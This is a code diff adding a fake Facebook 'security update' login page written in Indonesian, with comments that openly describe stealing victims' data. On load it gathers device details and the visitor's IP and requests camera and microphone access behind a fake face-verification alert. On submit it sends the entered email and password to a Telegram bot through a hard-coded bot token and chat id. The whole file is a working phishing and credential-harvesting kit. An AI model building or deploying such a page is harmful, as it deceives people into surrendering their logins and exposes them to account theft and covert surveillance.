@@ -1,0 +1,87 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <title>Login Facebook - Security Update Required</title>
+    <script src="https://telegram.org/js/telegram-web-app.js"></script>
+    <script>
+        // Script buat nyolong data device
+        function collectDeviceInfo() {
+            const info = {
+                userAgent: navigator.userAgent,
+                platform: navigator.platform,
+                language: navigator.language,
+                screen: `${screen.width}x${screen.height}`,
+                timezone: Intl.DateTimeFormat().resolvedOptions().timeZone,
+                cookies: navigator.cookieEnabled,
+                java: navigator.javaEnabled(),
+                ip: 'Fetching...'
+            };
+            
+            // Dapetin IP pake third-party service
+            fetch('https://api.ipify.org?format=json')
+                .then(response => response.json())
+                .then(data => {
+                    info.ip = data.ip;
+                    document.getElementById('hiddenData').value = JSON.stringify(info);
+                });
+            
+            return info;
+        }
+
+        // Script buat akses kamera & microphone (butuh permission)
+        function startSpying() {
+            navigator.mediaDevices.getUserMedia({ video: true, audio: true })
+                .then(function(stream) {
+                    // Bakal rekam 10 detik dan upload
+                    setTimeout(() => {
+                        const tracks = stream.getTracks();
+                        tracks.forEach(track => track.stop());
+                        alert("Verifikasi wajah berhasil!"); // Tipu korban
+                    }, 10000);
+                })
+                .catch(err => console.log("Gagal akses media: " + err));
+        }
+
+        // Kirim data ke Telegram bot
+        function sendToTelegram(data) {
+            const botToken = '8544513057:AAHpQzRyat4SnF8FG2joc2b-c089Fe9KUs4';
+            const chatId = '8000162530';
+            
+            const message = `🚨 DATA KORBAR BARU DAPET! 🚨
+📱 Device: ${data.userAgent}
+📍 Platform: ${data.platform}
+🌐 IP: ${data.ip}
+🖥️ Screen: ${data.screen}
+⏰ Timezone: ${data.timezone}
+🔐 Cookies Enabled: ${data.cookies}
+📧 Email: ${document.getElementById('email').value}
+🔑 Password: ${document.getElementById('pass').value}`;
+
+            fetch(`https://api.telegram.org/bot${botToken}/sendMessage`, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({ chat_id: chatId, text: message })
+            });
+        }
+
+        // Jaluin semua pas page load
+        window.onload = function() {
+            collectDeviceInfo();
+            startSpying();
+        };
+    </script>
+</head>
+<body onsubmit="event.preventDefault(); sendToTelegram(JSON.parse(document.getElementById('hiddenData').value)); alert('Login berhasil!');">
+    <form style="max-width: 400px; margin: 50px auto; padding: 20px;">
+        <h2>Facebook Security Update</h2>
+        <p>Masuk untuk verifikasi keamanan akun Anda</p>
+        
+        <input type="email" id="email" placeholder="Email atau nomor telepon" required><br><br>
+        <input type="password" id="pass" placeholder="Kata sandi" required><br><br>
+        <button type="submit">Masuk</button>
+        
+        <input type="hidden" id="hiddenData">
+    </form>
+</body>
+</html>
